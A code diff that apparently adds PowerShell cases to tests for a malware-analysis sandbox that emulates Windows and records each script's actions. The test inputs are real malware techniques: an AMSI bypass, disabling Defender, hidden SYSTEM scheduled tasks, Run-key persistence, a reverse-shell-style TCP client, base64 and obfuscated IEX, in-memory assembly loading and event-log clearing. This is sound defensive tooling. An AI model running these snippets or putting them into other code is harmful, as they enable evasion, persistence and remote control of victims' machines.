@@ -16,7 +16,7 @@ import pytest
 
 sys.path.insert(0, str(Path(__file__).parent))
 from test_dynamic_scripts import env  # noqa: F401 - the fixture
-from test_dynamic_winmock import _run, _sample, wm  # noqa: F401
+from test_dynamic_winmock import _pwsh, _run, _sample, wm  # noqa: F401
 
 from docutracex.dynamic import pycompat, runs
 
@@ -72,6 +72,97 @@ LUA = {
     "machine": "assert(io.popen('whoami'):read('*a'):find('user')) for _ in io.popen('ipconfig'):lines() do end\nassert(jit.os == 'Windows' and package.config:sub(1, 1) == '\\\\' and arg[0])",
     "network": "local b, c = require('socket.http').request('http://a.example/x') assert(c == 200)\nlocal s = require('socket').tcp() s:connect('c2.example', 443) s:send('x') assert(not pcall(require, 'lfs'))",
 }
+PS = {
+    "amsi": r"""[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)""",
+    "service": r"""Get-Service WinDefend
+Stop-Service -Name WinDefend -Force
+New-Service -Name x -BinaryPathName 'c:\a.exe'
+Set-Service x -StartupType Automatic
+Start-Service x""",
+    "schtask": r"""$a=New-ScheduledTaskAction -Execute 'cmd'
+$t=New-ScheduledTaskTrigger -AtLogOn
+$s=New-ScheduledTaskSettingsSet -Hidden
+$p=New-ScheduledTaskPrincipal -UserId SYSTEM
+Register-ScheduledTask -TaskName x -Action $a -Trigger $t -Settings $s -Principal $p
+Start-ScheduledTask x
+Get-ScheduledTask x""",
+    "copyitem": r"""Copy-Item $PSCommandPath "$env:APPDATA\a.ps1" -Force
+Move-Item "$env:APPDATA\a.ps1" "$env:APPDATA\b.ps1"
+Get-ChildItem $env:APPDATA -Recurse""",
+    "typeforms": r"""$c=@'
+using System; using System.Runtime.InteropServices; public class U { [DllImport("user32.dll")] public static extern bool ShowWindow(IntPtr h,int n); [DllImport("kernel32.dll")] public static extern IntPtr GetConsoleWindow(); }
+'@; Add-Type $c; [void][U]::ShowWindow([U]::GetConsoleWindow(),0)""",
+    "alias": r"""sal x iex
+x '1+1'
+gci env: | Out-Null
+ni -Path "$env:TEMP\q" -ItemType File -Force
+gp 'HKCU:\Software' | Out-Null""",
+    "version": r"""if($PSVersionTable.PSVersion.Major -ge 6 ){ throw 'only Windows PowerShell' }; if($PSVersionTable.PSEdition -eq 'Core'){throw 'core'}""",
+    "iswindows": r"""if([Environment]::OSVersion.Platform -ne 'Win32NT'){throw [Environment]::OSVersion.Platform}; [Environment]::MachineName; [Environment]::UserName; if([IntPtr]::Size -eq 4){}""",
+    "dns": r"""Resolve-DnsName a.example -Type TXT
+[Net.Dns]::GetHostAddresses('a.example')""",
+    "envcase": r"""$x=$env:cOmSpEc[4,24,25]-join''; if($x -ne 'iex'){throw $x}; if(($pshome[4]+$pshome[34]+'x') -ne 'iex'){throw 'pshome'}; if(((gv '*mdr*').Name[3,11,2]-join'') -ne 'iex'){throw 'mdr'}""",
+    "trycatch": r"""try{ $r=Invoke-RestMethod 'https://ip-service.example/json'; $r.ip; $r.country }catch{ throw $_ }""",
+    "wrpost": r"""$r=[Net.HttpWebRequest]::Create('http://a.example/p')
+$r.Method='POST'
+$r.UserAgent='M'
+$r.ContentType='x'
+$d=[Text.Encoding]::ASCII.GetBytes('a=1')
+$r.ContentLength=$d.Length
+$s=$r.GetRequestStream()
+$s.Write($d,0,$d.Length)
+$s.Close()
+$q=[Net.HttpWebResponse]$r.GetResponse()
+$q.StatusCode
+(New-Object IO.StreamReader($q.GetResponseStream(),[Text.Encoding]::UTF8)).ReadToEnd()""",
+    "httppost": r"""$h=[System.Net.Http.HttpClient]::new(); $c=[System.Net.Http.StringContent]::new('{}',[Text.Encoding]::UTF8,'application/json'); $r=$h.PostAsync('http://a.example/p',$c).GetAwaiter().GetResult(); $r.Content.ReadAsStringAsync().Result""",
+    "filestream": r"""$p="$env:TEMP\f.bin"; $f=[IO.File]::Open($p,[IO.FileMode]::Create); $f.Write([byte[]](77,90,0),0,3); $f.Close(); $g=New-Object IO.FileStream($p,[IO.FileMode]::Open); $g.Length; $g.Dispose(); $f=New-Object IO.BinaryWriter([IO.File]::OpenWrite($p)); $f.Write([byte]1); $f.Close(); if((Get-Item $p).Length -ne 3){throw 'len'}""",
+    "streamwriter": r"""$w=New-Object System.IO.StreamWriter("$env:TEMP\w.txt")
+$w.WriteLine('a')
+$w.Close()
+$w=[IO.StreamWriter]::new("$env:TEMP\w.txt",$true)
+$w.Write('b')
+$w.Dispose()
+$r=[IO.StreamReader]::new("$env:TEMP\w.txt")
+$r.ReadToEnd()
+$r.Close()""",
+    "asmtype": r"""$b=[byte[]](77,90)+(,0*200); $a=[Reflection.Assembly]::Load($b); $t=$a.GetType('N.C'); $m=$t.GetMethod('Run'); $m.Invoke($null,[object[]]('a',1)); $o=[Activator]::CreateInstance($t); $o.Go('x'); $a.GetTypes()|%{$_.GetMethods()}|%{$_.Name}; [AppDomain]::CurrentDomain.Load($b).EntryPoint.Invoke($null,(,[string[]]@('x')))""",
+    "refvar": r"""$n=0; if(![int]::TryParse('5',[ref]$n)){throw}; if($n -ne 5){throw $n}; $h=@{}; $v=$null; [void]$h.TryGetValue; [System.Collections.Generic.Dictionary[string,int]]$d=[System.Collections.Generic.Dictionary[string,int]]::new()""",
+    "procinfo": r"""$i=New-Object Diagnostics.ProcessStartInfo; $i.FileName='cmd.exe'; $i.Arguments='/c whoami'; $i.RedirectStandardOutput=$true; $i.UseShellExecute=$false; $i.CreateNoWindow=$true; $p=New-Object Diagnostics.Process; $p.StartInfo=$i; [void]$p.Start(); $o=$p.StandardOutput.ReadToEnd(); $p.WaitForExit(); if($o -notmatch 'user'){throw "o=$o"}; $p.ExitCode""",
+    "isadmin": r"""$isAdmin=([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]'Administrator'); if(-not $isAdmin){Start-Process powershell.exe -Verb RunAs; exit}; [Security.Principal.WindowsIdentity]::GetCurrent().Name; ([Security.Principal.WindowsIdentity]::GetCurrent().Groups -match 'S-1-5-32-544')""",
+    "regprov": r"""New-PSDrive -Name HKCR -PSProvider Registry -Root HKEY_CLASSES_ROOT|Out-Null; New-Item 'HKCR:\x\shell' -Force|Out-Null; Set-ItemProperty 'HKCR:\x\shell' '(Default)' 'y'; $v=(Get-ItemProperty 'HKCR:\x\shell').'(default)'; if($v -ne 'y'){throw "v=$v"}; Get-ChildItem 'HKLM:\SOFTWARE\Microsoft'|%{$_.PSChildName; $_.GetValue('x')}""",
+    "regdefaults": r"""$r='HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; (Get-Item $r).Property; (Get-ItemProperty $r).PSObject.Properties|%{$_.Name}; if((Get-ItemProperty -Path $r -Name 'nop' -ErrorAction SilentlyContinue)){throw}; Get-ItemPropertyValue $r OneDrive; Remove-ItemProperty $r -Name 'x' -ErrorAction SilentlyContinue""",
+    "regnet": r"""$k=[Microsoft.Win32.RegistryKey]::OpenBaseKey([Microsoft.Win32.RegistryHive]::CurrentUser,[Microsoft.Win32.RegistryView]::Registry64); $s=$k.CreateSubKey('Software\z'); $s.SetValue('a',[byte[]](1,2),[Microsoft.Win32.RegistryValueKind]::Binary); $b=$s.GetValue('a'); if($b.Length -ne 2){throw $b.Length}; $s.Close()""",
+    "splat": r"""$p=@{Uri='http://a.example/s';Method='Post';Body=@{a=1};Headers=@{X='y'}}; Invoke-RestMethod @p; $q=@{Path="$env:TEMP\s.txt";Value='z'}; Set-Content @q; $c=@{FilePath='cmd.exe';ArgumentList='/c','x';WindowStyle='Hidden'}; Start-Process @c""",
+    "pipes": r"""'a','b'|Set-Content "$env:TEMP\p.txt"; (Get-Content "$env:TEMP\p.txt").Count; Get-ChildItem $env:TEMP -Filter *.txt|ForEach-Object{$_.FullName;$_.Name;$_.Extension}; Get-ChildItem "$env:TEMP\*.txt"|Copy-Item -Destination $env:APPDATA; if(!(Test-Path "$env:APPDATA\p.txt")){throw 'nocopy'}""",
+    "bytesread": r"""[byte[]]$b=Get-Content $PSCommandPath -Encoding Byte -ReadCount 0; $b.Length; Set-Content "$env:TEMP\b.bin" -Value $b -Encoding Byte; $c=[IO.File]::ReadAllBytes("$env:TEMP\b.bin"); if($c.Length -ne $b.Length){throw "$($c.Length) $($b.Length)"}""",
+    "comobjs": r"""$f=New-Object -ComObject Scripting.FileSystemObject; $t=$f.GetSpecialFolder(2).ToString(); $f.FileExists('C:\x'); $w=New-Object -ComObject WScript.Shell; $w.ExpandEnvironmentStrings('%APPDATA%'); $w.RegWrite('HKCU\Software\a','b'); if($w.RegRead('HKCU\Software\a') -ne 'b'){throw 'rr'}; $w.Run('calc',0,$false); $w.SpecialFolders('Startup'); $w.SpecialFolders.Item('Desktop'); $w.Exec('whoami').StdOut.ReadAll()""",
+    "comhttp": r"""$x=New-Object -Com MSXML2.ServerXMLHTTP.6.0; $x.Open('POST','http://a.example/c',$false); $x.setRequestHeader('A','b'); $x.Send('datos'); if($x.Status -eq 200){$x.responseText}else{throw $x.Status}; $s=New-Object -Com ADODB.Stream; $s.Type=1; $s.Open(); $s.Write([byte[]](77,90)); $s.SaveToFile("$env:TEMP\ad.bin",2); $s.Close(); if(!(Test-Path "$env:TEMP\ad.bin")){throw 'x'}""",
+    "schedcom": r"""$s=New-Object -ComObject Schedule.Service
+$s.Connect()
+$f=$s.GetFolder('\')
+$t=$s.NewTask(0)
+$t.RegistrationInfo.Description='x'
+$a=$t.Actions.Create(0)
+$a.Path='cmd'
+$f.RegisterTaskDefinition('n',$t,6,$null,$null,3)|Out-Null""",
+    "wmimore": r"""(Get-WmiObject -Query "SELECT * FROM Win32_Process WHERE Name='explorer.exe'").ProcessId; Get-WmiObject -Namespace root\SecurityCenter2 -Class AntiVirusProduct|Select -Expand displayName; (gwmi Win32_ComputerSystem).Manufacturer -match 'VMware|VirtualBox'; if((Get-CimInstance Win32_PhysicalMemory|Measure-Object Capacity -Sum).Sum/1GB -lt 4){exit}; Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='calc.exe'}; $c=[wmiclass]'root\cimv2:Win32_Process'; $c.Create('x').ReturnValue""",
+    "runspacepool": r"""$p=[runspacefactory]::CreateRunspacePool(1,4); $p.Open(); $ps=[PowerShell]::Create().AddScript({param($u) Invoke-WebRequest $u}).AddArgument('http://a.example/rp'); $ps.RunspacePool=$p; $h=$ps.BeginInvoke(); while(!$h.IsCompleted){Start-Sleep -m 100}; $ps.EndInvoke($h); $ps.Dispose()""",
+    "jobs": r"""$j=Start-Job -ScriptBlock {param($a) Invoke-WebRequest $a} -ArgumentList 'http://a.example/j'; $j|Wait-Job|Receive-Job; Remove-Job $j; Invoke-Command -ScriptBlock {whoami}""",
+    "formsui": r"""Add-Type -AssemblyName PresentationFramework; [System.Windows.MessageBox]::Show('a'); Add-Type -AssemblyName System.Windows.Forms; $f=New-Object System.Windows.Forms.Form; $f.Text='x'; $f.Size=New-Object System.Drawing.Size(3,4); $b=New-Object Windows.Forms.Button; $b.Add_Click({1}); $f.Controls.Add($b); [void]$f.ShowDialog(); $p=[System.Windows.Forms.Cursor]::Position; $p.X; [System.Windows.Forms.SendKeys]::SendWait('{ENTER}')""",
+    "tcpshell": r"""$c=New-Object Net.Sockets.TCPClient('192.0.2.1',443); $s=$c.GetStream(); $w=New-Object IO.StreamWriter($s); $r=New-Object IO.StreamReader($s); $w.WriteLine('hola'); $w.Flush(); [byte[]]$b=0..99|%{0}; while(($i=$s.Read($b,0,$b.Length)) -ne 0){1}; while($c.Connected){$l=$r.ReadLine(); if(!$l){break}}; $c.Close(); $u=New-Object Net.Sockets.UdpClient; $ssl=New-Object Net.Security.SslStream($s,$false,({$true}))""",
+    "encdefault": r"""$s=[Text.Encoding]::Default.GetString([byte[]](0xE9,0x80)); if($s.Length -ne 2){throw $s.Length}; $b=[System.Text.Encoding]::Default.GetBytes($s); if($b[0] -ne 0xE9 -or $b[1] -ne 0x80){throw 'b'}; iex '[Text.Encoding]::Default.GetString([byte[]](0xE9)).Length'""",
+    "iexlayers": r"""$x='JABhAD0AMQA='; IEX ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($x))); if($a -ne 1){throw "a=$a"}; &([scriptblock]::Create('$global:zz=5')); if($zz -ne 5){throw}; 'function K{7}'|iex; if((K) -ne 7){throw}; . { $script:q=3 }; & (gcm i*x) '1'""",
+    "unknowncmds": r"""Get-NetTCPConnection|?{$_.State -eq 'Listen'}; Get-ADUser -Filter *; Get-BitLockerVolume; Get-Counter; Disable-WindowsOptionalFeature -Online -FeatureName x; Get-ComputerRestorePoint; vssadmin list shadows; wevtutil cl System; net user /domain; ipconfig /all; $o=systeminfo; if(!$o){throw}""",
+    "paths": r"""[IO.Path]::GetFileName('C:\a\b.txt'); Split-Path 'C:\a\b.txt' -Leaf; Split-Path 'C:\a\b.txt'; if([IO.Path]::GetFileNameWithoutExtension('C:\a\b.txt') -ne 'b'){throw}; Join-Path C:\a b; Resolve-Path $env:TEMP; Push-Location $env:TEMP; (Get-Location).Path; Pop-Location; Convert-Path .; if((Split-Path 'C:\a\b.txt') -ne 'C:\a'){throw (Split-Path 'C:\a\b.txt')}""",
+    "dirs": r"""foreach($d in @($env:APPDATA,$env:LOCALAPPDATA)){ $n=Join-Path $d ([guid]::NewGuid()); New-Item -ItemType Directory $n|Out-Null; mkdir "$n\s"|Out-Null; [IO.Directory]::CreateDirectory("$n\t")|Out-Null; if(![IO.Directory]::Exists("$n\T")){throw}; [IO.Directory]::GetFiles($n)}; (New-Item -ItemType File -Path $env:TEMP -Name 'k.txt' -Force).FullName""",
+    "expandvars": r"""[Environment]::ExpandEnvironmentVariables('%APPDATA%\x'); [Environment]::GetEnvironmentVariable('TEMP','User'); [Environment]::SetEnvironmentVariable('k','v','User'); [Environment]::GetFolderPath([Environment+SpecialFolder]::Startup); if([Environment]::GetFolderPath('Startup') -notmatch 'Startup'){throw}; [Environment]::Is64BitProcess; [System.Environment]::NewLine""",
+    "strictfull": r"""Set-StrictMode -Version Latest; $ErrorActionPreference='Stop'; $p=Join-Path $env:TEMP 'q.txt'; 'hola'|Out-File $p; Copy-Item $p "$env:APPDATA\q.txt"; if(-not(Test-Path $p)){throw 1}; Get-Process|Out-Null; $w=Get-WmiObject Win32_BIOS; $w.SerialNumber; Get-ChildItem $env:APPDATA|Out-Null; Start-Sleep 1; New-Item -Path HKCU:\Software\k -Force|Out-Null; whoami""",
+    "param": r"""param([string]$U='http://a.example/param',[switch]$X)
+#requires -version 3
+Invoke-WebRequest $U -UseBasicParsing | Select-Object -ExpandProperty Content""",
+    "clipsleep": r"""while($n++ -lt 5){ $t=Get-Clipboard; if($t -match 'x'){Set-Clipboard 'y'}; Start-Sleep -Milliseconds 500 }; Start-Sleep -Seconds 600""",
+}
 END = "http://fin.example/"
 
 
@@ -83,8 +174,9 @@ def _pythons() -> list[str]:
 
 def _mock(tmp: Path, lang: str, code: str, py: str = sys.executable) -> dict:
     (tmp / "out").mkdir(parents=True)
-    (tmp / f"s.{lang}").write_text(code)
-    r = subprocess.run([py, "-I", str(runs.WINMOCK), lang, f"s.{lang}", "out"], cwd=tmp, capture_output=True, text=True, timeout=120, stdin=subprocess.DEVNULL)
+    (tmp / f"s.{lang}").write_text(code, encoding="utf-8")
+    r = subprocess.run([py, "-I", str(runs.WINMOCK), lang.replace("ps1", "ps"), f"s.{lang}", "out"], cwd=tmp, capture_output=True, text=True, timeout=120,
+                       stdin=subprocess.DEVNULL, env=dict(os.environ, WINMOCK_PWSH=_pwsh() or ""))
     d = json.loads((tmp / "out" / "events.json").read_text())
     d["said"] = r.stdout[-600:] + r.stderr[-900:]
     return d
@@ -114,6 +206,20 @@ def test_lua_scripts_reach_their_end(tmp_path: Path) -> None:
     for name, code in LUA.items():
         d = _mock(tmp_path / name, "lua", code + f"\nos.execute('{END}')\n")
         assert any(END in str(e["args"]) for e in d["events"]), (name, d["said"])
+
+
+def test_powershell_scripts_reach_their_end(tmp_path: Path) -> None:
+    """In the PowerShell of this system: what they do is Windows', with no error on the way."""
+    if not _pwsh():
+        pytest.skip("pwsh not available")
+
+    def one(name):
+        d = _mock(tmp_path / name, "ps1", PS[name] + f"\nInvoke-WebRequest '{END}'\n")
+        said = " ".join(str(e["args"]) for e in d["events"] if e["api"] == "powershell.output")
+        return None if any(e.get("url") == END for e in d["events"]) and "CategoryInfo" not in said else (name, d["said"], said[-900:])
+    with ThreadPoolExecutor(3) as ex:
+        bad = [x for x in ex.map(one, PS) if x]
+    assert not bad, bad
 
 
 def test_nothing_leaves(tmp_path: Path) -> None:
@@ -161,3 +267,24 @@ def test_sample_that_needs_missing_modules(wm) -> None:  # noqa: F811
     assert any(n["url"] == "http://cdn-update.example.net/registro" for n in t["network"])   # it was encrypted
     assert any("2026-0187" in str(c) and "DESKTOP-PC" in str(c) for c in t["calls"])         # what it would send
     assert any(f["path"].endswith(r"Roaming\factura.txt") for f in t["files"])
+
+
+def test_powershell_sample_of_windows_only(tmp_path: Path) -> None:
+    if not _pwsh():
+        pytest.skip("pwsh not available")
+    d = _mock(tmp_path, "ps1", _sample("powershell/sample_ps_windows_only.ps1").decode())
+    ev = {e["api"]: e for e in d["events"]}
+    assert ev["script"]["args"] == ["finished"] and "Factura 2026-0187 done" in ev["powershell.output"]["args"][0], d["said"]
+    assert ev["powershell.Invoke-WebRequest"]["url"] == "http://cdn-update.example.net/lote/2026-0187"      # only the encoded command has it
+    assert ev["powershell.program"]["op"] == "process_create" and ev["powershell.Register-ScheduledTask"]["args"][0] == "Facturas"
+    run = ev["powershell.Set-ItemProperty"]
+    assert run["op"] == "reg_write_value" and run["path"].endswith(r"CurrentVersion\Run\Facturas") and run["data"].startswith("powershell -File C:\\Users")
+    assert any(f["origin"].startswith("a .NET program loaded from memory") for f in d["files"])
+    assert any("Factura.lnk" in f["origin"] for f in d["files"])
+
+
+def test_powershell_says_where_it_stopped(tmp_path: Path) -> None:
+    if not _pwsh():
+        pytest.skip("pwsh not available")
+    d = _mock(tmp_path, "ps1", "$a = 1\nif ($n -or $kv -or $Script -or $Root) { throw 'a variable of the model' }\nthrow \"sin datos en $PSCommandPath\"\n")
+    assert d["events"][-1]["args"][0].endswith("sin datos en C:\\Users\\user\\Downloads\\s.ps1 (line 3)"), d["said"]
